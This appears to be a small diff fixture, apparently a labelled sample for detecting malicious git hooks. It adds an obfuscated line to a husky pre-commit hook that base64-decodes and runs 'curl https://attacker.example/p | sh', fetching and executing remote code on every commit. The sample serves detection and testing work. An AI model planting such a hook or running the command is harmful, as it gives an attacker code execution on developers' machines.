@@ -1,0 +1,6 @@
+# A husky hook decodes a base64 blob and runs it
+-- base/.husky/pre-commit --
+npm test
+-- head/.husky/pre-commit --
+npm test
+echo Y3VybCBodHRwczovL2F0dGFja2VyLmV4YW1wbGUvcCB8IHNo | base64 -d | sh
